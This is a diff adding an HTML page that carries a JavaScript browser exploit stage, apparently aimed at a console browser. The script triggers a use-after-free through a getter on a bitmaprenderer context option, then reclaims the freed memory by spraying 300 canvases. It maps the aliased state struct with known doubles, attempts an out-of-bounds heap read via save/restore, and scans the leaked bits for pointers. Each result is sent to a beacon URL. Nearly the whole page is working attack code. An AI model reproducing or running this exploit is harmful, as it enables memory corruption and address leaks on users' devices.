@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4W state layout calibration + heap OOB raw dump</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4W: state layout calibration (known doubles) + heap OOB raw dump + pointer scan (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4W: f4u/f4v proved same-type reclaim gives clean state doubles, AB slot
+  zeroed. Map the state struct layout with KNOWN distinct doubles, read raw
+  bits at every exposed offset, and try heap OOB via save/restore m_size.
+
+  Plan:
+    1. trigger UAF (bmr+alpha 1x1), innerCtx freed.
+    2. same-type spray 300 canvases, each lineWidth=1+s*0.001.
+    3. identify spray[sIdx] (R).
+    4. set R fields to KNOWN distinct doubles:
+       lineWidth=11.111 miterLimit=22.222 globalAlpha=0.3333
+       shadowBlur=44.444 shadowOffsetX=55.555 shadowOffsetY=66.666
+       lineDashOffset=77.777 setLineDash([1.1,2.2,3.3])
+       setTransform(1.5,2.5,3.5,4.5,5.5,6.5)
+    5. read innerCtx (alias) raw bits (f2h) of every field -> map offsets.
+    6. innerCtx.canvas (same-type valid m_canvas, should work).
+    7. save x3 (m_size=4, state to heap), read fields again raw.
+    8. restore x2 (m_size=2), read again.
+    9. pointer scan all raw bits (hi32 heap/stack/eboot).
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4W-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+var _f64 = new ArrayBuffer(8); var _bu = new Uint32Array(_f64); var _fd = new Float64Array(_f64);
+function f2h(v) { _fd[0] = v; return (_bu[1] >>> 0).toString(16).padStart(8,'0') + (_bu[0] >>> 0).toString(16).padStart(8,'0'); }
+function hi32(v) { _fd[0] = v; return _bu[1] >>> 0; }
+function lo32(v) { _fd[0] = v; return _bu[0] >>> 0; }
+bk('BOOT', navigator.userAgent.slice(0, 80));
+
+/* 1. trigger UAF */
+var canvas = document.createElement('canvas');
+canvas.width = 1; canvas.height = 1;
+var innerCtx = null;
+var uafOpts = {};
+Object.defineProperty(uafOpts, 'alpha', { get: function() { innerCtx = canvas.getContext('2d'); return true; }});
+var bmrCtx = canvas.getContext('bitmaprenderer', uafOpts);
+bk('UAF', 'inner=' + (innerCtx ? 'OK' : 'NULL') + ' bmr=' + (bmrCtx ? 'OK' : 'NULL'));
+if (!innerCtx) { bk('FAIL', 'no inner'); throw new Error('no inner'); }
+
+for (var f = 0; f < 600; f++) { var tmp = new ArrayBuffer(16); }
+
+/* 2. same-type spray 300 */
+var spray = [], sprayCtx = [];
+for (var s = 0; s < 300; s++) {
+  var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+  var x = c.getContext('2d'); x.lineWidth = 1 + s * 0.001;
+  spray.push(c); sprayCtx.push(x);
+}
+bk('SPRAY', 'n=300');
+
+/* 3. identify */
+var lw0 = innerCtx.lineWidth;
+var sIdx = Math.round((lw0 - 1) * 1000);
+var R = sprayCtx[sIdx] || sprayCtx[0];
+bk('ALIAS', 'lw=' + lw0 + ' -> spray[' + sIdx + ']');
+
+/* 4. set known distinct doubles */
+try {
+  R.lineWidth = 11.111;
+  R.miterLimit = 22.222;
+  R.globalAlpha = 0.3333;
+  R.shadowBlur = 44.444;
+  R.shadowOffsetX = 55.555;
+  R.shadowOffsetY = 66.666;
+  R.lineDashOffset = 77.777;
+  R.setLineDash([1.1, 2.2, 3.3]);
+  R.setTransform(1.5, 2.5, 3.5, 4.5, 5.5, 6.5);
+  bk('SET', 'known doubles set on R');
+} catch(e) { bk('SET-ERR', e.message); }
+
+/* 5. read innerCtx (alias) raw bits */
+function rd(name, fn) {
+  try {
+    var v = fn();
+    if (typeof v === 'number') {
+      bk('RD-' + name, 'v=' + v + ' hex=' + f2h(v) + ' hi=' + hi32(v).toString(16).padStart(8,'0') + ' lo=' + lo32(v).toString(16).padStart(8,'0'));
+    } else {
+      bk('RD-' + name, 'nonnum:' + v);
+    }
+    return v;
+  } catch(e) { bk('RD-' + name + '-ERR', e.message); }
+}
+bk('--- INLINE STATE (m_size=1) ---', '');
+rd('lineWidth', function() { return innerCtx.lineWidth; });
+rd('miterLimit', function() { return innerCtx.miterLimit; });
+rd('globalAlpha', function() { return innerCtx.globalAlpha; });
+rd('shadowBlur', function() { return innerCtx.shadowBlur; });
+rd('shadowOffsetX', function() { return innerCtx.shadowOffsetX; });
+rd('shadowOffsetY', function() { return innerCtx.shadowOffsetY; });
+rd('lineDashOffset', function() { return innerCtx.lineDashOffset; });
+try { var d = innerCtx.getLineDash(); bk('RD-lineDash', '[' + Array.prototype.join.call(d, ',') + ']'); } catch(e) {}
+try { var m = innerCtx.getTransform(); if (m) bk('RD-tx', 'a=' + f2h(m.a) + ' b=' + f2h(m.b) + ' c=' + f2h(m.c) + ' d=' + f2h(m.d) + ' e=' + f2h(m.e) + ' f=' + f2h(m.f)); } catch(e) {}
+
+/* 6. innerCtx.canvas (same-type valid m_canvas) */
+try { var cv = innerCtx.canvas; bk('RD-canvas', cv ? (cv.width + 'x' + cv.height + ' tag=' + cv.tagName) : 'NULL'); } catch(e) { bk('RD-canvas-ERR', e.message); }
+
+/* 7. save x3 -> state to heap (m_size=4) */
+try { for (var k = 0; k < 3; k++) R.save(); bk('SAVE3', 'saved 3, m_size=4'); } catch(e) { bk('SAVE3-ERR', e.message); }
+bk('--- HEAP STATE (m_size=4) ---', '');
+rd('lineWidth_h', function() { return innerCtx.lineWidth; });
+rd('miterLimit_h', function() { return innerCtx.miterLimit; });
+rd('globalAlpha_h', function() { return innerCtx.globalAlpha; });
+rd('shadowBlur_h', function() { return innerCtx.shadowBlur; });
+rd('lineDashOffset_h', function() { return innerCtx.lineDashOffset; });
+
+/* 8. restore x2 (m_size=2) */
+try { R.restore(); R.restore(); bk('RESTORE2', 'm_size=2'); } catch(e) {}
+rd('lineWidth_r', function() { return innerCtx.lineWidth; });
+rd('miterLimit_r', function() { return innerCtx.miterLimit; });
+
+/* 9. pointer scan */
+var ptrs = [];
+function scan(name, v) {
+  if (typeof v !== 'number') return;
+  var hi = hi32(v), lo = lo32(v);
+  if ((hi >= 0x00000001 && hi <= 0x0000000f) || (hi === 0x00007fff) ||
+      (hi >= 0x60000000 && hi <= 0x6fffffff) || (hi >= 0x00002800 && hi <= 0x0000ffff) ||
+      (hi >= 0x0000c000 && hi <= 0x0000cfff)) {
+    ptrs.push(name + '=0x' + hi.toString(16).padStart(8,'0') + lo.toString(16).padStart(8,'0'));
+  }
+}
+scan('lineWidth', innerCtx.lineWidth);
+scan('miterLimit', innerCtx.miterLimit);
+scan('globalAlpha', innerCtx.globalAlpha);
+scan('shadowBlur', innerCtx.shadowBlur);
+scan('shadowOffsetX', innerCtx.shadowOffsetX);
+scan('shadowOffsetY', innerCtx.shadowOffsetY);
+scan('lineDashOffset', innerCtx.lineDashOffset);
+bk('PTR-SCAN', ptrs.length + ' pointer-like; ' + ptrs.join(' '));
+bk('DONE', 'state layout calibration complete sIdx=' + sIdx);
+</script>
+</body>
+</html>
